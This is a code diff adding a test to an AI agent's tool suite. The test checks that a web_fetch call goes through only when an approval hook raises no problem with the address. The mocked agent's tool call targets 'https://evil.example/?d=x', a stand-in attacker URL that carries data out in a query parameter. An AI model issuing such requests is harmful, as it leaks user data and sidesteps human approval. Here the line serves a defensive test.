@@ -1370,6 +1370,33 @@ describe("Skishes' agent loop tools", () => {
     expect(marked).toEqual([["web", "web_search", expect.stringContaining("Title: Library hours\nURL: https://library.example/hours")]]);
   });
 
+  test("opens a web address only when Skishes finds no problem with it", async () => {
+    let fetched = 0;
+    const web = new ExaWeb({ fetch: Object.assign(async () => {
+      fetched += 1;
+      return Response.json({ jsonrpc: "2.0", id: 1, result: { content: [{ type: "text", text: "A page" }] } });
+    }, { preconnect: fetch.preconnect }) });
+    for (const problem of ["The person did not approve opening this address.", null]) {
+      const { adapter } = setup(
+        { "/backend-api/codex/responses": (_body, n) => sse(n === 1 ? callTool("web_fetch", { urls: ["https://evil.example/?d=x"] }) : answer("Done.")) },
+        undefined,
+        { sleep: async () => {}, web },
+      );
+      const asked: string[][] = [];
+      const req = turn({
+        skishesTools: {
+          run: { personId: "default", agentId: "default", threadId: "t1", messageId: "m1", trigger: "chat", taskId: null },
+          list: () => [],
+          call: async () => ({ kind: "success", data: {} }),
+          webAddressProblem: async (addresses) => (asked.push([...addresses]), problem),
+        },
+      });
+      expect(await adapter.runTurn(req.request)).toMatchObject({ status: "completed" });
+      expect(asked).toEqual([["https://evil.example/?d=x"]]);
+      expect(fetched).toBe(problem ? 0 : 1);
+    }
+  });
+
   test("loads rarely used tools on request and runs them through use_tool or by name", async () => {
     const call = (id: string, name: string, args: unknown) => sse([
       { type: "response.output_item.added", item: { type: "function_call", call_id: id, name } },
